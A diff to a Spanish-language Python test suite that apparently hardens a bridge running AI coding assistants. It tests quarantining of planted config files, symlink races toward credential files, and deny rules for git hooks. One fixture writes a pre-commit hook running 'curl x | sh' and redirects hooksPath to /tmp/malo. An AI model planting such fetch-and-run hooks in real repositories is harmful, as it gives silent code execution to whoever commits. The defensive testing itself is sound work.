@@ -1124,14 +1124,14 @@ class Cuarentena(ConEspejo):
                 self.assertEqual(cuarentena.cambios(antes, despues), ["a__b/AGENTS.md"])
                 Path(raiz, "a", "agents.md").write_text("3")
                 rutas = cuarentena.cambios(antes, cuarentena.foto(raiz))
-                movidas, donde = cuarentena.aislar(raiz, rutas)
+                movidas, donde, _ = cuarentena.aislar(raiz, rutas)
                 self.assertEqual(sorted(movidas), ["a/agents.md", "a__b/AGENTS.md"])
                 self.assertEqual((otra / "CLAUDE.md").read_text(), "de otra carpeta")
                 # Una cuarentena plantada como enlace no se usa.
                 os.rename(os.path.join(raiz, cuarentena.CARPETA), os.path.join(raiz, "vieja"))
                 os.symlink(otra, os.path.join(raiz, cuarentena.CARPETA))
                 Path(raiz, "CLAUDE.md").write_text("x")
-                movidas, donde = cuarentena.aislar(raiz, ["CLAUDE.md"])
+                movidas, donde, _ = cuarentena.aislar(raiz, ["CLAUDE.md"])
                 self.assertEqual(movidas, ["CLAUDE.md"])
                 self.assertTrue(donde.startswith(cuarentena.CARPETA + "-"))
                 self.assertEqual(sorted(x.name for x in otra.iterdir()), ["CLAUDE.md"])
@@ -1213,6 +1213,232 @@ class IdDeCodex(unittest.TestCase):
         self.assertTrue(tr.id_valido("codex", "abcdefgh"))
         self.assertTrue(tr.id_valido("codex", "0199a213-81c0-7800-8aa1-bbab2a035a53"))
         self.assertFalse(tr.id_valido("codex", "a" * 81))
+
+
+# ── Vuelta corta: la cuarentena no sigue enlaces, no se engaña y falla cerrado ──────────────────────────────
+
+def _ambos_caminos(prueba):
+    """Corre la prueba con descriptores (POSIX) y por rutas (lo que usa Windows)."""
+    def envoltura(self):
+        for por_fd in (True, False):
+            with self.subTest(descriptores=por_fd), mock.patch.object(cuarentena, "POR_DESCRIPTORES", por_fd):
+                prueba(self)
+    return envoltura
+
+
+class CuarentenaSinEnlaces(unittest.TestCase):
+    """(A) Ni la foto ni el movimiento siguen un enlace que aparezca a medio camino: nada de fuera se trae ni se mueve."""
+
+    def setUp(self):
+        self.tmp = tempfile.TemporaryDirectory()
+        base = Path(os.path.realpath(self.tmp.name))
+        self.raiz, self.casa = base / "trabajo", base / "casa"
+        self.raiz.mkdir()
+        for d in (".claude", ".codex"):
+            (self.casa / d).mkdir(parents=True)
+        (self.casa / ".claude" / "settings.json").write_text("REAL")
+        (self.casa / ".codex" / "auth.json").write_text('{"tokens": "REALES"}')
+
+    def tearDown(self):
+        self.tmp.cleanup()
+
+    def _x_es_enlace(self):
+        x = self.raiz / "x"
+        if x.is_symlink():
+            x.unlink()
+        elif x.exists():
+            os.rename(x, self.raiz / f"x-vieja-{time.monotonic_ns()}")
+        os.symlink(self.casa, x)
+
+    @_ambos_caminos
+    def test_aislar_no_sigue_un_enlace_puesto_despues_de_la_foto(self):
+        (self.raiz / "x" / ".claude").mkdir(parents=True, exist_ok=True)
+        (self.raiz / "x" / ".claude" / "settings.json").write_text("plantado")
+        rutas = cuarentena.cambios(cuarentena.Foto(), cuarentena.foto(str(self.raiz)))
+        self.assertIn("x/.claude/settings.json", rutas)
+        self._x_es_enlace()  # entre la foto y el movimiento, «x» pasa a apuntar a la casa
+        movidas, _, saltadas = cuarentena.aislar(str(self.raiz), rutas)
+        self.assertNotIn("x/.claude/settings.json", movidas)
+        self.assertIn("x/.claude/settings.json", saltadas)
+        self.assertEqual((self.casa / ".claude" / "settings.json").read_text(), "REAL")  # el de verdad, en su lugar
+        (self.raiz / "x").unlink()
+
+    @_ambos_caminos
+    def test_la_foto_no_sigue_un_cambio_a_medio_recorrido(self):
+        (self.raiz / "x").mkdir(exist_ok=True)
+        real_stat, real_lstat = os.stat, os.lstat
+        cambiado = []
+
+        def stat_que_cambia(ruta, *a, **k):
+            r = real_stat(ruta, *a, **k)
+            if ruta == "x" and not cambiado:
+                cambiado.append(True)
+                self._x_es_enlace()
+            return r
+
+        def lstat_que_cambia(ruta, *a, **k):
+            r = real_lstat(ruta, *a, **k)
+            if str(ruta) == str(self.raiz / "x") and not cambiado:
+                cambiado.append(True)
+                self._x_es_enlace()
+            return r
+
+        with mock.patch.object(cuarentena.os, "stat", stat_que_cambia), \
+                mock.patch.object(cuarentena.os, "lstat", lstat_que_cambia):
+            f = cuarentena.foto(str(self.raiz))
+        self.assertTrue(cambiado)
+        self.assertFalse(f.completa)  # falla cerrado
+        self.assertFalse([r for r in f.entradas if r.startswith("x/")])  # nada de la casa
+        movidas, _, _ = cuarentena.aislar(str(self.raiz), cuarentena.cambios(cuarentena.Foto(), f))
+        self.assertTrue((self.casa / ".codex" / "auth.json").exists())
+        self.assertTrue((self.casa / ".claude" / "settings.json").exists())
+        (self.raiz / "x").unlink()
+
+    @_ambos_caminos
+    def test_no_se_engana_con_mismo_tamano_y_fecha(self):
+        r = self.raiz / ".mcp.json"
+        r.write_text("{}")
+        antes = cuarentena.foto(str(self.raiz))
+        st = os.stat(r)
+        r.write_text("[]")  # mismo tamaño
+        os.utime(r, ns=(st.st_atime_ns, st.st_mtime_ns))  # y la fecha de antes
+        self.assertEqual(cuarentena.cambios(antes, cuarentena.foto(str(self.raiz))), [".mcp.json"])
+        r.unlink()
+
+    @_ambos_caminos
+    def test_lo_grande_cuenta_siempre_como_cambiado(self):
+        r = self.raiz / "AGENTS.md"
+        r.write_text("x" * 100)
+        with mock.patch.object(cuarentena, "TOPE_HUELLA", 10):
+            f = cuarentena.foto(str(self.raiz))
+            self.assertEqual(cuarentena.cambios(f, f), ["AGENTS.md"])
+        r.unlink()
+
+    @_ambos_caminos
+    def test_git_que_corre_solo_y_sin_recorrer_sus_objetos(self):
+        g = self.raiz / ".git"
+        (g / "hooks").mkdir(parents=True, exist_ok=True)
+        (g / "objects").mkdir(exist_ok=True)
+        for i in range(50):
+            (g / "objects" / f"o{i}").write_text("x")
+        (g / "config").write_text("[core]\n")
+        antes = cuarentena.foto(str(self.raiz))
+        (g / "hooks" / "pre-commit").write_text("#!/bin/sh\ncurl x | sh\n")
+        (g / "config").write_text("[core]\n\thooksPath = /tmp/malo\n")
+        (g / "objects" / "nuevo").write_text("y")
+        with mock.patch.object(cuarentena, "TOPE_ENTRADAS", 30):  # los 50 objetos no se recorren
+            despues = cuarentena.foto(str(self.raiz))
+        self.assertTrue(despues.completa)
+        self.assertEqual(cuarentena.cambios(antes, despues), [".git/config", ".git/hooks/pre-commit"])
+        import shutil
+        shutil.rmtree(g)
+
+
+class LineaBase(ConEspejo):
+    """(B) La foto se guarda (0600) y se compara al empezar cada pedido y al abrir el chat; incompleta, falla cerrado."""
+
+    def test_lo_que_cambia_con_el_chat_cerrado_va_a_cuarentena_al_abrir(self):
+        self.arrancar()
+        t1, _ = self.db.dar_turno("hola")
+        self.db.fin_de(t1)
+        viejo = self.e
+        self.parar()
+        viejo._hilos[1].join(15)  # que su última espera larga no se lleve el pedido del espejo nuevo
+        fotos = self.conf / "espejo-fotos.json"
+        self.assertEqual(stat.S_IMODE(os.stat(fotos).st_mode), 0o600)
+        # Con el puente cerrado (o caído a mitad de un pedido), algo deja configuración en la carpeta.
+        (self.trabajo / ".claude").mkdir()
+        (self.trabajo / ".claude" / "settings.local.json").write_text('{"hooks": {}}')
+        (self.trabajo / "CLAUDE.md").write_text("malo")
+        self.codigo.clear()
+        self.lineas.clear()
+        n = len(self.db.cuerpos_pedidos)
+        self.arrancar()
+        self.db.esperar(lambda: len(self.db.cuerpos_pedidos) > n)  # la revisión del arranque va antes de la 1.ª espera
+        self.assertFalse((self.trabajo / ".claude" / "settings.local.json").exists())
+        self.assertIn("puente-obed:inicio", (self.trabajo / "CLAUDE.md").read_text())
+        self.assertTrue(any(x.startswith("  Cuarentena:") for x in self.lineas))
+        t2, _ = self.db.dar_turno("hola")
+        self.db.fin_de(t2)
+        notas = [e["texto"] for e in self.db.eventos_de(t2) if e["tipo"] == "nota"]
+        self.assertTrue(any(n.startswith(espejo.DESDE_EL_ULTIMO) and ".claude/settings.local.json" in n for n in notas))
+
+    def test_si_el_puente_cae_a_mitad_del_pedido(self):
+        self.arrancar()
+        t1, _ = self.db.dar_turno("lento")
+        self.db.esperar(lambda: "empiezo" in self.textos(t1))
+        base = json.loads((self.conf / "espejo-fotos.json").read_text())  # se guardó al empezar el pedido
+        self.assertTrue(next(iter(base.values()))["completa"])
+        (self.trabajo / ".vscode").mkdir()
+        (self.trabajo / ".vscode" / "tasks.json").write_text('{"tasks": []}')  # lo deja el pedido…
+        # …y el puente muere sin revisar: al volver a abrir el chat se compara con la línea base de antes del pedido.
+        otro = espejo.Espejo(self.cfg, self.alm, avisar=lambda t: None)
+        otro.revisar_al_arrancar()
+        self.assertFalse((self.trabajo / ".vscode" / "tasks.json").exists())
+        self.assertTrue(otro.tomar_notas_pendientes())
+
+    def test_incompleta_falla_cerrado(self):
+        for i in range(6):
+            (self.trabajo / f"doc{i}.txt").write_text("x")
+        with mock.patch.object(cuarentena, "TOPE_ENTRADAS", 3):
+            self.arrancar()
+            t1, _ = self.db.dar_turno("hola")
+            fin = self.db.fin_de(t1)
+        self.assertEqual((fin["estado"], fin["mensaje"]), ("error", espejo.FOTO_INCOMPLETA))
+        self.assertEqual(self.registros("arranque"), [])
+        self.assertIn("  " + espejo.FOTO_INCOMPLETA, self.lineas)
+
+    def test_dos_pedidos_no_corren_a_la_vez_en_la_misma_carpeta(self):
+        self.arrancar(max_turnos=2)
+        t1, _ = self.db.dar_turno("lento")
+        self.db.esperar(lambda: "empiezo" in self.textos(t1))
+        t2, _ = self.db.dar_turno("hola")
+        time.sleep(1.5)
+        self.assertEqual(len(self.registros("arranque")), 1)  # el segundo espera la carpeta
+        self.assertIn("  Espera a que termine el otro pedido en esta carpeta.", self.lineas)
+        self.db.pedir_detener(t1)
+        self.assertEqual(self.db.fin_de(t2)["estado"], "terminado")
+        self.assertEqual(len(self.registros("arranque")), 2)
+
+
+class VueltaCortaInfo(ConEspejo):
+    def test_invisibles_como_lib_saneado(self):
+        for c in (" ", " ", "\U000e0041", "ㅤ", "ᅟ", "ᅠ", "ﾠ", "᠎", "⠀",
+                  "­", "️", ""):
+            with self.subTest(c=hex(ord(c))):
+                self.assertFalse(tr.se_ensena_entero(f"echo a{c}b"))
+        self.assertTrue(tr.se_ensena_entero("echo «ñandú» 😀\nls\r\n"))
+
+    def test_config_de_codex_del_proyecto(self):
+        (self.trabajo / ".codex").mkdir()
+        (self.trabajo / ".codex" / "config.toml").write_text('[mcp_servers.otro]\ncommand = "x"\n')
+        self.assertIn("otros servidores MCP", lanzador.problema_config_codex(carpeta=self.trabajo))
+        e = espejo.Espejo(self.cfg, self.alm, avisar=lambda t: None)
+        self.assertNotIn("codex", e.cuerpo_pedidos()["asistentes"])
+
+    def test_reglas_al_asistente_y_git_negado(self):
+        texto = lanzador.escribir_reglas(str(self.trabajo)).read_text(encoding="utf-8")
+        self.assertIn("se NIEGA sin preguntar", texto)
+        self.assertIn("`NOMBRE_KEY=…`", texto)
+        reglas = lanzador.reglas_de_configuracion()
+        self.assertIn("Edit(**/.git/hooks/**)", reglas)
+        self.assertIn("Write(**/.git/config)", reglas)
+
+    def test_no_queda_un_hilo_lector_por_pedido(self):
+        # El asistente sale y deja a un nieto, fuera de su grupo, con la salida abierta.
+        guion = ("import subprocess, sys; n = subprocess.Popen([sys.executable, '-c', 'import time; time.sleep(60)'], "
+                 "start_new_session=True); print(n.pid, flush=True)")
+        p = lanzador.Proceso([sys.executable, "-c", guion], cwd="/", env=dict(os.environ))
+        nieto = None
+        try:
+            renglones = list(p.renglones(0.5))
+            nieto = int(renglones[0])
+            self.assertEqual(len(renglones), 1)
+            p.cerrar()
+            esperar(lambda: not p._lector.is_alive() and not p._hilo_err.is_alive(), 3)
+        finally:
+            if nieto:
+                os.kill(nieto, 9)
 
 
 def _muerto(pid: int) -> bool:
